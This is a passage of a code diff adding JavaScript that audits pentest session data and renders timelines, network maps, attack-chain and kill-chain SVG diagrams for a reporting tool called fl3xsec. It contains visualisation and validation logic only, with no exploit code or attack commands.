+      if (ipSeen[h.ip]) warn('network', 'host:' + h.id, 'duplicate IP ' + h.ip + ' (' + ipSeen[h.ip] + ' and ' + h.id + ')');
+      ipSeen[h.ip] = h.id;
+      if (rawAll && !rawAll.includes(h.ip))
+        warn('network', 'host:' + h.id, 'IP ' + h.ip + ' not found in any embedded raw output — [VERIFY] or fix');
+    } else {
+      warn('network', 'host:' + h.id, 'host ' + h.id + ' has no ip');
+    }
+    (h.services || []).forEach(s => {
+      const p = Number(s.port);
+      if (!(p >= 1 && p <= 65535)) warn('network', 'host:' + h.id, 'invalid port "' + s.port + '" on ' + h.id);
+      const proto = s.proto || 'tcp';
+      const portStr = String(s.port);
+      const evidence = rawAll.includes(portStr + '/' + proto) || rawAll.includes(portStr) ||
+        (s.service && rawAll.includes(s.service));
+      if (rawAll && !evidence)
+        warn('network', 'host:' + h.id, 'port ' + portStr + '/' + proto + ' (' + (s.service || '?') + ') not found in any raw output on ' + h.id);
+    });
+  });
+
+  (S.edges || []).forEach((e, i) => {
+    const key = 'edge:' + i;
+    if (!nodeIds.has(e.from)) warn('network', key, 'edge ' + (e.label || i) + ' has unknown source ' + e.from);
+    if (!nodeIds.has(e.to)) warn('network', key, 'edge ' + (e.label || i) + ' has unknown target ' + e.to);
+    if (e.command && !cmdIds.has(e.command)) warn('network', key, 'edge references unknown command ' + e.command);
+    if (/reverse/i.test(e.payload || '')) {
+      const src = (S.actors || []).find(a => a.id === e.from) || (S.hosts || []).find(h => h.id === e.from);
+      if (!src || !src.ip)
+        warn('attack', key, 'reverse payload ' + e.payload + ' with no callback address on its source — add the LHOST ip');
+    }
+  });
+
+  (S.chains || []).forEach(ch => {
+    (ch.steps || []).forEach((st, j) => {
+      const key = 'step:' + ch.id + ':' + j;
+      if (st.host && !hostIds.has(st.host)) warn('kill', key, 'chain step "' + trunc(st.label, 26) + '" references unknown host ' + st.host);
+      if (!st.event) warn('kill', key, 'chain step "' + trunc(st.label, 26) + '" has no event provenance — add the CMD id');
+      else if (!cmdIds.has(st.event)) warn('kill', key, 'chain step references unknown command ' + st.event);
+      if (st.privilege && !PRIVS.some(p => p[0] === st.privilege))
+        warn('kill', key, 'unknown privilege "' + st.privilege + '" — falls in the last lane');
+    });
+  });
+}
+
+/* ---------------- svg helpers ---------------- */
+
+function svgOpen(w, h) {
+  return '<svg class="dsvg" xmlns="http://www.w3.org/2000/svg" viewBox="0 0 ' + w + ' ' + h + '" ' +
+    'font-family="inherit" role="img">' +
+    '<defs>' +
+    '<marker id="m-scan" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0 L10 5 L0 10 z" fill="var(--accent)"/></marker>' +
+    '<marker id="m-expl" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0 L10 5 L0 10 z" fill="var(--sev-high)"/></marker>' +
+    '<marker id="m-auth" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0 L10 5 L0 10 z" fill="var(--sev-medium)"/></marker>' +
+    '<marker id="m-dim" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="6" markerHeight="6" orient="auto-start-reverse"><path d="M0 0 L10 5 L0 10 z" fill="var(--ink-dim)"/></marker>' +
+    '</defs>';
+}
+function svgClose() { return '</svg>'; }
+
+/* ---- estimated glyph metrics per text class: [width per char, line height].
+   Deliberately conservative (wide) so fitText truncates early rather than
+   late — the geometry audit below treats these as the truth. ---- */
+const GLYPH = {
+  'ip':          [8.2, 13],
+  'hname':       [6.6, 10.5],
+  'hmeta':       [5.9, 10],
+  'svc':         [6.3, 10],
+  'more':        [6.0, 9.5],
+  'actor-label': [6.9, 11],
+  'actor-ip':    [6.3, 10],
+  'edge-cap':    [6.0, 9.5],
+  'badge-num':   [6.0, 9.5],
+  'legend-txt':  [6.7, 10.5],
+  'stage-name':  [6.9, 10.5],
+  'step-label':  [6.9, 11.5],
+  'step-ref':    [5.7, 9],
+  'dg-title':    [6.9, 11]
+};
+function textW(cls, s) { const g = GLYPH[cls] || [6.5, 10]; return g[0] * String(s).length; }
+function fitText(s, maxW, cls) {
+  s = String(s == null ? '' : s);
+  const g = GLYPH[cls] || [6.5, 10];
+  const maxChars = Math.max(4, Math.floor(maxW / g[0]));
+  return s.length > maxChars ? s.slice(0, maxChars - 1) + '\u2026' : s;
+}
+
+/* ---- geometry collector: every emitted text registers an estimated
+   bbox; every box registers a rect. geoEnd() warns on any text that
+   leaves its own box, overlaps a foreign box, or overlaps another
+   text. Layout regressions become draft warnings, mechanically. ---- */
+let GEO = null;
+function geoBegin() { GEO = { rects: [], texts: [] }; }
+function geoRect(x, y, w, h, owner) { if (GEO) GEO.rects.push({ x, y, w, h, owner }); }
+function svgText(cls, x, y, s, owner, anchor, inner) {
+  const g = GLYPH[cls] || GLYPH[String(cls).split(' ')[0]] || [6.5, 10];
+  const w = g[0] * String(s).length;
+  const x0 = anchor === 'middle' ? x - w / 2 : anchor === 'end' ? x - w : x;
+  if (GEO) GEO.texts.push({ x: x0, y: y - g[1] * 0.8, w, h: g[1], owner, s: String(s) });
+  return '<text class="' + cls + '"' + (anchor ? ' text-anchor="' + anchor + '"' : '') +
+    ' x="' + x + '" y="' + y + '">' + (inner != null ? inner : esc(s)) + '</text>';
+}
+function hit(a, b, t) {
+  return a.x < b.x + b.w - t && b.x < a.x + a.w - t &&
+         a.y < b.y + b.h - t && b.y < a.y + a.h - t;
+}
+function geoEnd(pane) {
+  if (!GEO) return;
+  const T = 3, rects = GEO.rects, texts = GEO.texts;
+  texts.forEach(tx => {
+    const own = tx.owner != null ? rects.find(r => r.owner === tx.owner) : null;
+    if (own && (tx.x < own.x - T || tx.y < own.y - T ||
+        tx.x + tx.w > own.x + own.w + T || tx.y + tx.h > own.y + own.h + T))
+      warn(pane, null, 'text "' + trunc(tx.s, 24) + '" overflows its own box — layout bug');
+  });
+  texts.forEach(tx => {
+    rects.forEach(r => {
+      if (r.owner === tx.owner) return;
+      if (hit(tx, r, T))
+        warn(pane, null, 'text "' + trunc(tx.s, 24) + '" overlaps a diagram box — layout bug');
+    });
+  });
+  for (let i = 0; i < texts.length; i++)
+    for (let j = i + 1; j < texts.length; j++)
+      if (texts[i].owner !== texts[j].owner && hit(texts[i], texts[j], T))
+        warn(pane, null, 'text "' + trunc(texts[i].s, 18) + '" collides with "' + trunc(texts[j].s, 18) + '" — layout bug');
+  GEO = null;
+}
+function lines(x, y, cls, text, maxW, maxLines, lh, owner) {
+  const g = GLYPH[cls] || [6.5, 10];
+  const ls = wrap(text, Math.max(6, Math.floor(maxW / g[0])), maxLines);
+  return ls.map((l, i) => svgText(cls, x, y + i * lh, l, owner))
+    .join('');
+}
+
+/* ---------------- header ---------------- */
+
+function renderMast(S) {
+  const m = S.meta || {};
+  const hosts = S.hosts || [], commands = S.commands || [];
+  const svcCount = hosts.reduce((n, h) => n + (h.services || []).length, 0);
+  const h = '<div class="masthead"><span class="wordmark">fl3xsec</span>' +
+    '<span class="tagline">pentest session diagrams</span></div>' +
+    '<h1 class="session-title">' + esc(m.title || 'Untitled session') + '</h1>' +
+    '<div class="meta-grid">' +
+    '<div><div class="mg-k">client</div><div class="mg-v">' + esc(m.client || '—') + '</div></div>' +
+    '<div><div class="mg-k">operator</div><div class="mg-v">' + esc(m.operator || '—') + '</div></div>' +
+    '<div><div class="mg-k">date</div><div class="mg-v mono">' + esc(m.date || '—') + '</div></div>' +
+    '<div><div class="mg-k">commands</div><div class="mg-v mono">' + commands.length + '</div></div>' +
+    '<div><div class="mg-k">hosts</div><div class="mg-v mono">' + hosts.length + '</div></div>' +
+    '<div><div class="mg-k">services</div><div class="mg-v mono">' + svcCount + '</div></div>' +
+    '<div><div class="mg-k">attack chains</div><div class="mg-v mono">' + (S.chains || []).length + '</div></div>' +
+    '</div>' +
+    (m.note ? '<p class="session-note">' + rich(m.note) + '</p>' : '');
+  document.getElementById('mast').innerHTML = h;
+}
+
+/* ---------------- timeline ---------------- */
+
+function renderTimeline(S) {
+  const hostById = {};
+  (S.hosts || []).forEach(h => { hostById[h.id] = h; });
+  const exploitCmds = new Set((S.edges || []).filter(e => e.kind === 'exploited').map(e => e.command));
+  let h = '';
+  (S.commands || []).forEach((c, i) => {
+    const refs = (c.hosts || []).map(r => {
+      const host = hostById[r];
+      const ok = host ? '' : ' style="border-color:var(--warn)"';
+      return '<span class="ref-chip"' + ok + '>' + esc(host ? (host.hostname || host.ip) : r + ' ?') + '</span>';
+    }).join('');
+    h += '<div class="tl-row' + (WARN.nodes.has('cmd:' + i) ? ' warn-out' : '') + '">' +
+      '<span class="tl-dot' + (exploitCmds.has(c.id) ? ' hot' : '') + '"></span>' +
+      '<div class="tl-card' + (WARN.nodes.has('cmd:' + i) ? ' warn-out' : '') + '">' +
+      '<div class="tl-head"><span class="tl-tool">' + esc(c.tool || 'cmd') + '</span>' +
+      '<span class="tl-id">' + esc(c.id || 'CMD-' + (i + 1)) + '</span>' +
+      '<span class="tl-sum">' + rich(c.summary || '') + '</span></div>' +
+      (c.command ? '<pre class="tl-cmd">' + esc(c.command) + '</pre>' : '') +
+      (refs ? '<div class="tl-refs">' + refs + '</div>' : '') +
+      (c.raw ? '<details class="tl-raw"><summary>raw output</summary><pre>' + rich(c.raw) + '</pre></details>' : '') +
+      '</div></div>';
+  });
+  return h || '<div class="empty-note">No commands in the SESSION object — paste scrollback between the FL3X-DATA markers.</div>';
+}
+
+/* ---------------- network diagram ---------------- */
+
+function renderNetwork(S) {
+  const hosts = (S.hosts || []).slice();
+  const actors = (S.actors || []).slice();
+  if (!hosts.length) return '<div class="empty-note">No hosts in the SESSION object.</div>';
+  geoBegin();
+
+  const AW = 168, AH = 66, ACTOR_X = 20, HOST_W = 252, HOST_GAP = 34;
+  const CORRIDOR_W = 170, GRID_Y0 = 70;
+  const cols = Math.min(3, Math.max(1, hosts.length));
+  const GRID_X = ACTOR_X + AW + CORRIDOR_W;
+  const colX = c => GRID_X + c * (HOST_W + HOST_GAP);
+  const gutterX = c => colX(c) - HOST_GAP / 2;
+  const CORR_Y = 48;
+
+  /* captions: incoming labeled exploit/auth edges become lines inside the
+     target card — labels never float over the routing lanes */
+  const caps = {};
+  hosts.forEach(h => { caps[h.id] = []; });
+  (S.edges || []).forEach((e, i) => {
+    if ((e.kind === 'exploited' || e.kind === 'authenticated') && (e.label || e.via) && caps[e.to])
+      caps[e.to].push({ e, i });
+  });
+
+  /* card metrics computed bottom-up, never guessed */
+  const metrics = hosts.map(host => {
+    const svcs = host.services || [];
+    const n = Math.min(SVC_CAP, svcs.length);
+    const more = svcs.length > SVC_CAP;
+    const ccaps = caps[host.id] || [];
+    let bottom = 60, moreBase = 0, capBase0 = 0;
+    if (n > 0) bottom = 72 + (n - 1) * 15.5 + 5;
+    if (more) { moreBase = bottom + 11; bottom = moreBase + 4; }
+    if (ccaps.length) { bottom += 6; capBase0 = bottom + 9; bottom = capBase0 + (ccaps.length - 1) * 15 + 5; }
+    return { h: bottom + 6, n, more, moreBase, capBase0, ccaps, svcs };
+  });
+
+  const rows = Math.ceil(hosts.length / cols);
+  const rowH = [];
+  for (let r = 0; r < rows; r++)
+    rowH[r] = Math.max.apply(null, metrics.slice(r * cols, (r + 1) * cols).map(m => m.h)) + 44;
+  const gridH = GRID_Y0 + rowH.reduce((a, b) => a + b, 0) - 44;
+  const actorsY0 = GRID_Y0;
+  const actorsBottom = actorsY0 + actors.length * (AH + 26) - 26;
+  const H = Math.max(actorsBottom, gridH) + 34;
+  const W = Math.max(colX(cols - 1) + HOST_W + 20, 760);
+
+  const pos = {};
+  let out = svgOpen(W, H);
+  out += svgText('dg-title', 20, 30, 'network — ' + hosts.length + ' host' + (hosts.length > 1 ? 's' : '') + ' · ' +
+    hosts.reduce((n, h) => n + (h.services || []).length, 0) + ' services', null);
+
+  let ay = actorsY0;
+  actors.forEach(a => {
+    pos[a.id] = { x: ACTOR_X, y: ay, w: AW, h: AH };
+    geoRect(ACTOR_X, ay, AW, AH, a.id);
+    out += '<g class="node">' +
+      '<rect class="actor-box" x="' + ACTOR_X + '" y="' + ay + '" width="' + AW + '" height="' + AH + '" rx="9"/>' +
+      svgText('actor-label', ACTOR_X + 14, ay + 26, fitText(a.label || a.id, AW - 28, 'actor-label'), a.id) +
+      svgText('actor-ip', ACTOR_X + 14, ay + 46, fitText(a.ip || '', AW - 28, 'actor-ip'), a.id) +
+      '</g>';
+    ay += AH + 26;
+  });
+
+  let hy = GRID_Y0;
+  hosts.forEach((host, i) => {
+    const r = Math.floor(i / cols), c = i % cols;
+    if (c === 0 && i > 0) hy += rowH[r - 1];
+    const x = colX(c), y = hy, m = metrics[i];
+    pos[host.id] = { x, y, w: HOST_W, h: m.h, col: c };
+    geoRect(x, y, HOST_W, m.h, host.id);
+    const warnOut = WARN.nodes.has('host:' + host.id) ? ' warn-out' : '';
+    out += '<g class="node' + warnOut + '">' +
+      '<rect class="host-box" x="' + x + '" y="' + y + '" width="' + HOST_W + '" height="' + m.h + '" rx="9"/>' +
+      svgText('ip', x + 14, y + 24, fitText(host.ip || host.id, HOST_W - 28, 'ip'), host.id) +
+      svgText('hname', x + 14, y + 40, fitText(host.hostname || '—', HOST_W - 28, 'hname'), host.id) +
+      svgText('hmeta', x + 14, y + 54, fitText([host.os, host.domain ? host.domain + ' domain' : ''].filter(Boolean).join(' · '), HOST_W - 28, 'hmeta'), host.id);
+    m.svcs.slice(0, m.n).forEach((s, j) => {
+      const port = String(s.port) + '/' + (s.proto || 'tcp');
+      const rest = ' ' + (s.service || '?') + (s.version ? ' · ' + s.version : '');
+      const restFit = fitText(rest, HOST_W - 28 - textW('svc', port), 'svc');
+      out += svgText('svc', x + 14, y + 72 + j * 15.5, port + restFit, host.id, null,
+        '<tspan class="p">' + esc(port) + '</tspan>' + esc(restFit));
+    });
+    if (m.more)
+      out += svgText('more', x + 14, y + m.moreBase, '+ ' + (m.svcs.length - m.n) + ' more services', host.id);
+    m.ccaps.forEach((cap, k) => {
+      const e = cap.e;
+      const text = '\u25c0 ' + [e.label, e.via].filter(Boolean).join(' · ');
+      out += svgText('edge-cap' + (e.kind === 'authenticated' ? ' auth' : ''),
+        x + 14, y + m.capBase0 + k * 15, fitText(text, HOST_W - 28, 'edge-cap'), host.id);
+    });
+    out += '</g>';
+  });
+
+  /* routing: orthogonal paths through reserved empty lanes only.
+     - actor -> host: actor right edge -> vertical in the target column's
+       left gutter -> into the target's left edge
+     - host -> host: source left edge -> source gutter -> top corridor ->
+       target gutter -> into the target's left edge
+     - host -> actor: source gutter -> corridor -> down into the actor top
+     No path segment ever crosses a card rectangle. */
+  const actorIdSet = new Set(actors.map(a => a.id));
+  const actorEdges = [], hostEdges = [];
+  (S.edges || []).forEach((e, i) => {
+    const a = pos[e.from], b = pos[e.to];
+    if (!a || !b) return;
+    if (actorIdSet.has(e.from)) actorEdges.push({ e, i, a, b });
+    else hostEdges.push({ e, i, a, b });
+  });
+
+  const gutterUse = {};
+  const useGutter = (col, key) => { (gutterUse[col] = gutterUse[col] || []).push(key); };
+  const laneOff = (col, key) => {
+    const g = gutterUse[col] || [];
+    const idx = g.indexOf(key), n = g.length;
+    if (idx < 0 || n < 2) return 0;
+    return Math.max(-14, Math.min(14, (idx - (n - 1) / 2) * 7));
+  };
+  const attach = {};
+  const attachY = (actorId, k, n) => {
+    if (n < 2) return pos[actorId].y + AH / 2;
+    return pos[actorId].y + 16 + k * (AH - 32) / (n - 1);
+  };
+  const attachCount = {};
+  actorEdges.forEach(t => {
+    if (t.b.col != null) useGutter(t.b.col, 'k' + t.i);
+    attachCount[t.e.from] = (attachCount[t.e.from] || 0) + 1;
+  });
+  hostEdges.forEach(t => {
+    useGutter(t.a.col, 'h' + t.i);
+    if (t.b.col != null && t.b.col !== t.a.col) useGutter(t.b.col, 'h' + t.i);
+  });
+  const seen = {};
+  actorEdges.forEach(t => {
+    const k = seen[t.e.from] = (seen[t.e.from] || 0);
+    attach[t.i] = attachY(t.e.from, k, attachCount[t.e.from]);
+    seen[t.e.from]++;
+  });
+
+  const drawEdge = (t, d) => {
+    const kd = EDGE_KINDS[t.e.kind] || EDGE_KINDS.connects;
+    const warnOut = WARN.nodes.has('edge:' + t.i) ? ' warn-out' : '';
+    out += '<path class="edge ' + kd.cls + warnOut + '" d="' + d + '" marker-end="url(#' + kd.marker + ')"><title>' +
+      esc((t.e.label || t.e.kind) + (t.e.command ? ' · ' + t.e.command : '')) + '</title></path>';
+  };
+
+  actorEdges.forEach((t, ai) => {
+    const y1 = attach[t.i] != null ? attach[t.i] : t.a.y + AH / 2;
+    if (t.b.col == null) {
+      const gx = t.b.x + t.b.w + 16;
+      drawEdge(t, 'M ' + (t.a.x + t.a.w) + ' ' + y1 + ' H ' + gx + ' V ' + (t.b.y + t.b.h / 2) + ' H ' + (t.b.x + t.b.w));
+      return;
+    }
+    const y2 = t.b.y + t.b.h / 2;
+    if (t.b.col === 0) {
+      const gx = gutterX(0) + laneOff(0, 'k' + t.i);
+      drawEdge(t, 'M ' + (t.a.x + t.a.w) + ' ' + y1 + ' H ' + gx + ' V ' + y2 + ' H ' + (t.b.x - 1));
+    } else {
+      const trunkX = 200 + (ai % 6) * 24;
+      const topY = 46 + (ai % 4) * 4;
+      const gx = gutterX(t.b.col) + laneOff(t.b.col, 'k' + t.i);
+      drawEdge(t, 'M ' + (t.a.x + t.a.w) + ' ' + y1 + ' H ' + trunkX + ' V ' + topY + ' H ' + gx + ' V ' + y2 + ' H ' + (t.b.x - 1));
+    }
+  });
+
+  hostEdges.forEach((t, hi) => {
+    const sc = t.a.col;
+    const sy = t.a.y + t.a.h / 2;
+    const sg = gutterX(sc) + laneOff(sc, 'h' + t.i);
+    if (t.b.col == null) {
+      const corrY = CORR_Y + (hi % 3) * 4;
+      drawEdge(t, 'M ' + t.a.x + ' ' + sy + ' H ' + sg + ' V ' + corrY + ' H ' + (t.b.x + t.b.w / 2) + ' V ' + (t.b.y - 1));
+      return;
+    }
+    const tg = gutterX(t.b.col) + laneOff(t.b.col, 'h' + t.i);
+    const ty = t.b.y + t.b.h / 2;
+    if (sc === t.b.col)
+      drawEdge(t, 'M ' + t.a.x + ' ' + sy + ' H ' + sg + ' V ' + ty + ' H ' + (t.b.x - 1));
+    else {
+      const corrY = CORR_Y + (hi % 3) * 4;
+      drawEdge(t, 'M ' + t.a.x + ' ' + sy + ' H ' + sg + ' V ' + corrY + ' H ' + tg + ' V ' + ty + ' H ' + (t.b.x - 1));
+    }
+  });
+
+  geoEnd('network');
+  return out + svgClose();
+}
+
+/* ---------------- attack chain diagram ---------------- */
+
+function renderAttack(S) {
+  const edges = (S.edges || []).filter(e => e.kind === 'exploited' || e.kind === 'authenticated');
+  if (!edges.length) return '<div class="empty-note">No exploitation or authentication edges in the SESSION object.</div>';
+  geoBegin();
+
+  const byId = {};
+  (S.hosts || []).forEach(h => { byId[h.id] = h; });
+  (S.actors || []).forEach(a => { byId[a.id] = a; });
+  const attacker = (S.actors || [])[0] || byId[edges[0].from];
+  const attackerId = attacker ? attacker.id : 'attacker';
+
+  const AW = 190, AH = 76, AX = 30, VW = 240, VH = 76, VX = 620;
+  const ROW = 148;
+  const LEG_BASE = 96 + edges.length * ROW + 10;
+  const H = LEG_BASE + edges.length * 18 + 30;
+  const W = 950;
+
+  let out = svgOpen(W, H);
+  out += svgText('dg-title', 30, 34, 'attack chain — ' + edges.length + ' exploitation' + (edges.length > 1 ? 's' : '') + ' / authentications', null);
+
+  const actorY = H / 2 - AH / 2;
+  geoRect(AX, actorY, AW, AH, attackerId);
+  out += '<g class="node">' +
+    '<rect class="actor-box" x="' + AX + '" y="' + actorY + '" width="' + AW + '" height="' + AH + '" rx="9"/>' +
+    svgText('actor-label', AX + 16, H / 2 - 6, fitText(attacker ? (attacker.label || attacker.id) : 'attacker', AW - 32, 'actor-label'), attackerId) +
+    svgText('actor-ip', AX + 16, H / 2 + 18, fitText(attacker ? (attacker.ip || '') : '', AW - 32, 'actor-ip'), attackerId) + '</g>';
+
+  /* arrows carry numbered badges (opaque bubbles on the line), never raw
+     text; the label data lives in the color-keyed legend at the bottom */
+  const kindVar = e => e.kind === 'authenticated' ? 'var(--sev-medium)' : 'var(--sev-high)';
+  const kindCls = e => e.kind === 'authenticated' ? ' auth' : '';
+
+  edges.forEach((e, i) => {
+    const v = byId[e.to];
+    const ownerId = v ? v.id : 'v' + i;
+    const y = 96 + i * ROW;
+    const warnOut = WARN.nodes.has('edge:' + (S.edges || []).indexOf(e)) ? ' warn-out' : '';
+    geoRect(VX, y, VW, VH, ownerId);
+    out += '<g class="node' + warnOut + '">' +
+      '<rect class="host-box" x="' + VX + '" y="' + y + '" width="' + VW + '" height="' + VH + '" rx="9"/>' +
+      svgText('ip', VX + 14, y + 25, fitText(v ? (v.ip || v.id) : e.to, VW - 28, 'ip'), ownerId) +
+      svgText('hname', VX + 14, y + 42, fitText(v ? (v.hostname || '—') : '?', VW - 28, 'hname'), ownerId) +
+      svgText('hmeta', VX + 14, y + 58, fitText(v ? [v.os, v.domain].filter(Boolean).join(' · ') : '', VW - 28, 'hmeta'), ownerId) + '</g>';
+
+    const k = EDGE_KINDS[e.kind];
+    const x1 = AX + AW, x2 = VX;
+    const yA = H / 2, yV = y + 34;
+    const mx = (x1 + x2) / 2;
+    out += '<path class="edge ' + k.cls + warnOut + '" d="M ' + x1 + ' ' + yA + ' C ' + mx + ' ' + yA + ', ' + mx + ' ' + yV + ', ' + x2 + ' ' + yV + '" marker-end="url(#' + k.marker + ')"><title>' + esc(e.label || e.kind) + '</title></path>';
+    if (/reverse/i.test(e.payload || '')) {
+      const yc = y + 56;
+      out += '<path class="edge cb" d="M ' + x2 + ' ' + yc + ' C ' + mx + ' ' + yc + ', ' + mx + ' ' + (yA + 40) + ', ' + x1 + ' ' + (yA + 40) + '" marker-end="url(#m-dim)"/>';
+    }
+    const midY = (yA + yV) / 2;
+    out += '<circle class="badge" cx="' + mx + '" cy="' + midY + '" r="8.5" fill="var(--paper)" stroke="' + kindVar(e) + '" stroke-width="2"/>' +
+      svgText('badge-num' + kindCls(e), mx, midY + 3.5, String(i + 1), null, 'middle');
+  });
+
+  /* bottom legend: one numbered, color-keyed entry per arrow —
+     red circle + red text for exploited, amber for authenticated,
+     payload callbacks folded into their edge's entry */
+  out += '<line class="stage-line" x1="30" y1="' + (LEG_BASE + 2) + '" x2="' + (W - 30) + '" y2="' + (LEG_BASE + 2) + '"/>';
+  edges.forEach((e, i) => {
+    const v = byId[e.to];
+    const victim = v ? (v.ip || v.id) : e.to;
+    const parts = [String(i + 1) + ' \u00b7 ' + ([e.label, e.via].filter(Boolean).join(' \u00b7 ') || e.kind),
+      '\u2192 ' + victim];
+    if (/reverse/i.test(e.payload || '')) parts.push('\u21c4 ' + e.payload + ' (callback)');
+    const y = LEG_BASE + 18 + i * 18;
+    out += '<circle class="legend-dot" cx="38" cy="' + (y - 4) + '" r="5" fill="' + kindVar(e) + '"/>' +
+      svgText('legend-txt' + kindCls(e), 50, y, fitText(parts.join('  '), W - 70, 'legend-txt'), null);
+  });
+
+  geoEnd('attack');
+  return out + svgClose();
+}
+
+/* ---------------- kill chain diagram ---------------- */
+
+function renderKill(S) {
+  const chains = S.chains || [];
+  if (!chains.length) return '<div class="empty-note">No chains in the SESSION object.</div>';
+  const hostById = {};
+  (S.hosts || []).forEach(h => { hostById[h.id] = h; });
+
+  const NW = 234, NH = 70, COL = 272, NODES_Y0 = 116, CORR_Y = 90;
+  let out = '';
+
+  chains.forEach((ch, ci) => {
+    geoBegin();
+    const buckets = new Map();
+    PRIVS.forEach(p => buckets.set(p[0], []));
+    buckets.set('other', []);
+    (ch.steps || []).forEach(st => {
+      if (buckets.has(st.privilege)) buckets.get(st.privilege).push(st);
+      else buckets.get('other').push(st);
+    });
+    const cols = [...buckets.entries()].filter(([, arr]) => arr.length).map(([name]) => name);
+    const colIdx = {};
+    cols.forEach((c, i) => { colIdx[c] = i; });
+    const maxRows = Math.max(...cols.map(c => buckets.get(c).length), 1);
+    const W = Math.max(30 + cols.length * COL + 10, 640);
+    const nodes = [];
+    let outSvg = svgOpen(W, NODES_Y0 + maxRows * (NH + 26) + 20);
+
+    outSvg += svgText('dg-title', 30, 34, fitText(ch.title || 'chain ' + (ci + 1), W - 60, 'dg-title'), null);
+    cols.forEach((c, i) => {
+      const x = 30 + i * COL;
+      const color = c === 'other' ? 'var(--ink-dim)' : 'var(--priv-' + c + ')';
+      outSvg += '<line class="stage-line" x1="' + x + '" y1="52" x2="' + (x + NW) + '" y2="52"/>' +
+        '<circle cx="' + (x + 5) + '" cy="70" r="5" fill="' + color + '"/>' +
+        svgText('stage-name', x + 16, 74, fitText(c, NW - 20, 'stage-name'), null);
+    });
+
+    const ys = {};
+    cols.forEach(c => { ys[c] = NODES_Y0; });
+    (ch.steps || []).forEach((st, j) => {
+      const c = buckets.has(st.privilege) ? st.privilege : 'other';
+      const x = 30 + colIdx[c] * COL;
+      const y = ys[c];
+      ys[c] += NH + 26;
+      const color = c === 'other' ? 'var(--ink-dim)' : 'var(--priv-' + c + ')';
+      const key = 'step:' + ch.id + ':' + j;
+      const warnOut = WARN.nodes.has(key) ? ' warn-out' : '';
+      const host = st.host ? hostById[st.host] : null;
+      const ref = [st.host ? (host ? (host.ip + ' · ' + (host.hostname || '')) : st.host) : '', st.event || ''].filter(Boolean).join('  ·  ');
+      const ownerId = ch.id + ':' + j;
+      geoRect(x, y, NW, NH, ownerId);
+      outSvg += '<g class="node' + warnOut + '">' +
+        '<rect class="step-box" x="' + x + '" y="' + y + '" width="' + NW + '" height="' + NH + '" rx="7"/>' +
+        '<rect class="step-bar" x="' + x + '" y="' + y + '" width="5" height="' + NH + '" rx="2.5" fill="' + color + '"/>' +
+        lines(x + 16, y + 24, 'step-label', st.label, NW - 32, 2, 16, ownerId) +
+        svgText('step-ref', x + 16, y + 58, fitText(ref, NW - 32, 'step-ref'), ownerId) +
+        (warnOut ? '<title>Draft warning on this step — see the warning list below.</title>' : '') +
+        '</g>';
+      nodes.push({ x, y, w: NW, h: NH, c });
+    });
+
+    /* connectors: same-column steps link vertically in the gap. Cross-column
+       steps leave through the source-side gutter and enter the target's
+       near edge — adjacent columns get a direct elbow, wider jumps travel
+       the top corridor between the stage headers and the first nodes (a
+       reserved empty lane). No segment ever crosses a step box. */
+    const GUT = (COL - NW) / 2;
+    for (let j = 0; j < nodes.length - 1; j++) {
+      const a = nodes[j], b = nodes[j + 1];
+      if (b.c === a.c) {
+        outSvg += '<path class="edge scan" d="M ' + (a.x + a.w / 2) + ' ' + (a.y + a.h) + ' V ' + (b.y - 2) + '" marker-end="url(#m-scan)"/>';
+        continue;
+      }
+      const y1 = a.y + a.h / 2, y2 = b.y + b.h / 2;
+      const fwd = colIdx[b.c] > colIdx[a.c];
+      const leave = fwd ? a.x + a.w : a.x;
+      const enter = fwd ? b.x - 1 : b.x + b.w + 1;
+      const gOut = fwd ? a.x + a.w + GUT : a.x - GUT;
+      const gIn = fwd ? b.x - GUT : b.x + b.w + GUT;
+      if (Math.abs(colIdx[b.c] - colIdx[a.c]) === 1)
+        outSvg += '<path class="edge scan" d="M ' + leave + ' ' + y1 + ' H ' + gOut + ' V ' + y2 + ' H ' + enter + '" marker-end="url(#m-scan)"/>';
+      else {
+        const corrY = CORR_Y + (j % 3) * 5;
+        outSvg += '<path class="edge scan" d="M ' + leave + ' ' + y1 + ' H ' + gOut + ' V ' + corrY + ' H ' + gIn + ' V ' + y2 + ' H ' + enter + '" marker-end="url(#m-scan)"/>';
+      }
+    }
+    geoEnd('kill');
+    out += outSvg + svgClose();
+  });
+
+  const legend = '<div class="legend">' + PRIVS.map(p =>
+    '<span class="li"><span class="dot" style="background:' + p[1] + '"></span>' + p[0] + '</span>').join('') + '</div>';
+  return legend + '<div style="display:flex;flex-direction:column;gap:28px">' + out + '</div>';
+}
+
+/* ---------------- evidence tab ---------------- */
+
+function renderEvidence(S) {
+  let h = '';
+  (S.commands || []).forEach(c => {
+    h += '<div class="ev-block">' +
+      '<div class="ev-head"><span class="tl-tool">' + esc(c.tool || 'cmd') + '</span>' +
+      '<span class="tl-id">' + esc(c.id || '') + '</span>' +
+      '<span class="tl-sum">' + rich(c.summary || '') + '</span></div>' +
+      (c.command ? '<div class="ev-cmd">' + esc(c.command) + '</div>' : '') +
+      (c.raw ? '<pre class="ev-raw">' + rich(c.raw) + '</pre>' : '') +
+      '</div>';
+  });
+  return h || '<div class="empty-note">No raw output embedded.</div>';
+}
+
+/* ---------------- render orchestration ---------------- */
+
+function paneShell(no, id, title, note, body, legend) {
+  return '<section class="pane" id="pane-' + id + '">' +
+    '<header class="pane-h"><h2><span class="pane-no">' + no + '</span>' + title + '</h2>' +
+    '<p class="pane-note">' + note + '</p>' + (legend || '') + '</header>' +
+    '<div class="pane-body" id="body-' + id + '">' + body + '</div>' +
+    '<div class="pane-warns" id="warn-' + id + '"></div></section>';
+}
+
+function render() {
+  const S = (typeof SESSION !== 'undefined' && SESSION) || {};
+  WARN.total = 0; WARN.byPane = {}; WARN.nodes = new Set();
+  runAudits(S);
+  renderMast(S);
+
+  const tabs = [['timeline', 'timeline', 'Session timeline',
+    'Every command of the session in order — tool badge, summary, host refs, collapsible raw. Dots go red on exploitation commands.']];
+  if ((S.hosts || []).length)
+    tabs.push(['network', 'network', 'Network diagram',
+      'Hosts and services discovered by the session, with the scan/exploitation edges between actors and targets.']);
+  if ((S.edges || []).some(e => e.kind === 'exploited' || e.kind === 'authenticated'))
